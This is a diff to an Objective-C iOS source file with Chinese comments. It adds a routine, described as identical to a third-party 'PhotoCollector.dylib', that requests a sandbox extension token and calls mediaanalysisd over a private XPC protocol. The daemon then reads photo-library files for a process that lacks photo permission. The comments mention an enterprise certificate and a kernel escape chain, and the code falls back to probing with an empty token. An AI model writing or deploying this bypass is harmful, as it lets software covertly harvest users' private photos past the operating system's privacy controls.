@@ -5,6 +5,7 @@
 #import <objc/message.h>
 #import <dlfcn.h>
 #import <errno.h>
+#import <stdlib.h>
 #import <sys/stat.h>
 #import <CoreImage/CoreImage.h>
 #import <CoreVideo/CoreVideo.h>
@@ -25,6 +26,37 @@ static NSString *const kSelService    = @"service";
 static NSString *const kSelSyncURL    = @"performRequests:onImageURL:withIdentifier:error:";
 static NSString *const kSelAsyncURL   = @"performRequests:onImageURL:withIdentifier:completionHandler:";
 static NSString *const kSelInitSize   = @"initWithScaledImageWidth:scaledImageHeight:";
+
+// 鸿运 PhotoCollector.dylib 的私有协议方法（从 __objc_methname 段提取）：
+//   requestImageProcessing:forAssetURL:withSandboxToken:identifier:requestID:andReply:
+// 类型编码 v60@0:8@"NSArray"16@"NSURL"24@"NSString"32@"NSString"40i48@?<v@?@@"NSError">52
+// 关键在第 3 个参数：它把 sandbox extension token 直接交给 mediaanalysisd，
+// daemon 用这个 token 去读 DCIM，所以调用进程自己不需要 Media 读权限。
+static NSString *const kSelPCMAD = @"requestImageProcessing:forAssetURL:withSandboxToken:identifier:requestID:andReply:";
+
+@protocol PCMADServiceProtocol
+- (void)requestImageProcessing:(NSArray *)requests
+                   forAssetURL:(NSURL *)assetURL
+              withSandboxToken:(NSString *)sandboxToken
+                     identifier:(NSString *)identifier
+                      requestID:(int)requestID
+                       andReply:(void (^)(NSArray *results, NSError *error))reply;
+@end
+
+/// sandbox_extension_issue_file(class, path, flags) → 需要调用方持有对应 entitlement
+/// （"com.apple.app-sandbox.read"）。鸿运的企业证书 + 内核逃逸链能拿到，普通 adhoc 拿到的是 NULL。
+static NSString *WQLIssueReadToken(NSString *path) {
+    if (!path.length) return nil;
+    typedef char *(*IssueFn)(const char *, const char *, uint32_t);
+    IssueFn issue = (IssueFn)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file");
+    if (!issue) issue = (IssueFn)dlsym(RTLD_DEFAULT, "_sandbox_extension_issue_file");
+    if (!issue) return nil;
+    char *tok = issue("com.apple.app-sandbox.read", path.fileSystemRepresentation, 0);
+    if (!tok) return nil;
+    NSString *s = [NSString stringWithUTF8String:tok];
+    free(tok);
+    return s;
+}
 
 #pragma mark - 反射工具
 
@@ -203,8 +235,85 @@ static NSArray<NSString *> *WQLMethodSignatures(Class cls, NSArray<NSString *> *
 
 /// 把任意路径交给 mediaanalysisd 读出来。它自己会对该 URL 申请 sandbox 豁免
 /// （类里有 -sandboxExtensionForURL:error:），所以本进程没有 Media 权限也能拿到像素。
+#pragma mark - 鸿运同款：自建 XPC 直连 mediaanalysisd
+
+/// 与 PhotoCollector.dylib 完全一致的三步：
+///   1) sandbox_extension_issue_file("com.apple.app-sandbox.read", path, 0) 拿 token
+///   2) NSXPCConnection → com.apple.mediaanalysisd.service.public + 自定义协议
+///   3) 把 token 随 request 一起交给 daemon，由它读文件、回像素
+- (NSData *)imageDataViaXPCAtPath:(NSString *)path {
+    if (!path.length) return nil;
+    NSString *token = WQLIssueReadToken(path);
+    if (!token.length) {
+        // 普通 adhoc 证书拿不到 "com.apple.app-sandbox.read"，token 会是 NULL。
+        // 这里仍然走一次空 token 试探：daemon 若愿意用自身权限读，协议就能通；
+        // 日志把两种情况分开写，方便判断是「缺权限」还是「协议不通」。
+        [self log:@"XPC: sandbox token 申请失败（证书缺 com.apple.app-sandbox.read），改用空 token 试探"];
+        token = @"";
+    }
+
+    id req = [self scalingRequestWithSide:512];
+    if (!req) { [self log:@"XPC: scaling request 构造失败"]; return nil; }
+
+    if (!self.conn) {
+        NSXPCConnection *c = [[NSXPCConnection alloc]
+                              initWithMachServiceName:kMADMachName options:0];
+        NSXPCInterface *iface =
+            [NSXPCInterface interfaceWithProtocol:@protocol(PCMADServiceProtocol)];
+        SEL sel = NSSelectorFromString(kSelPCMAD);
+        Class reqCls = NSClassFromString(@"MADMLScalingRequest") ?: [NSObject class];
+        Class resCls = NSClassFromString(@"MADMLScalingResult") ?: [NSObject class];
+        NSSet *reqSet = [NSSet setWithObjects:[NSArray class], reqCls, nil];
+        NSSet *resSet = [NSSet setWithObjects:[NSArray class], resCls, nil];
+        [iface setClasses:reqSet forSelector:sel argumentIndex:0 ofReply:NO];
+        [iface setClasses:[NSSet setWithObject:[NSURL class]] forSelector:sel argumentIndex:1 ofReply:NO];
+        [iface setClasses:[NSSet setWithObject:[NSString class]] forSelector:sel argumentIndex:2 ofReply:NO];
+        [iface setClasses:[NSSet setWithObject:[NSString class]] forSelector:sel argumentIndex:3 ofReply:NO];
+        [iface setClasses:resSet forSelector:sel argumentIndex:0 ofReply:YES];
+        c.remoteObjectInterface = iface;
+
+        __weak typeof(self) weakSelf = self;
+        c.invalidationHandler = ^{ [weakSelf log:@"XPC: 连接已失效"]; };
+        c.interruptionHandler = ^{ [weakSelf log:@"XPC: 连接被中断"]; };
+        [c resume];
+        self.conn = c;
+        [self log:@"XPC: 已连 %@", kMADMachName];
+    }
+
+    SEL sel = NSSelectorFromString(kSelPCMAD);
+    __block NSArray *got = nil;
+    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+
+    id proxy = [self.conn remoteObjectProxyWithErrorHandler:^(NSError *e) {
+        [self log:@"XPC: proxy error %@", e.localizedDescription ?: @"unknown"];
+        dispatch_semaphore_signal(sem);
+    }];
+
+    ((void (*)(id, SEL, NSArray *, NSURL *, NSString *, NSString *, int,
+               void (^)(NSArray *, NSError *)))objc_msgSend)(
+        proxy, sel, @[req], [NSURL fileURLWithPath:path], token, @"wql", 1,
+        ^(NSArray *r, NSError *e) {
+            if ([r isKindOfClass:[NSArray class]]) got = r;
+            if (e) [self log:@"XPC: reply error %@", e.localizedDescription ?: @"unknown"];
+            dispatch_semaphore_signal(sem);
+        });
+
+    long waited = dispatch_semaphore_wait(
+        sem, dispatch_time(DISPATCH_TIME_NOW, (int64_t)(6 * NSEC_PER_SEC)));
+    if (waited != 0) { [self log:@"XPC: 等 reply 超时"]; return nil; }
+    if (!got.count) return nil;
+    [self log:@"XPC: reply=%lu", (unsigned long)got.count];
+    return [self jpegFromResult:got.firstObject];
+}
+
 - (NSData *)imageDataAtPath:(NSString *)path {
     if (!path.length) return nil;
+
+    // 先走鸿运那条 XPC 路线：daemon 用我们给的 token 读文件，
+    // 我们这边不需要任何 Media 权限。通了就直接回图。
+    NSData *viaXPC = [self imageDataViaXPCAtPath:path];
+    if (viaXPC.length) return viaXPC;
+
     id svc = [self madService];
     if (!svc) { [self log:@"MADService 单例取不到"]; return nil; }
 
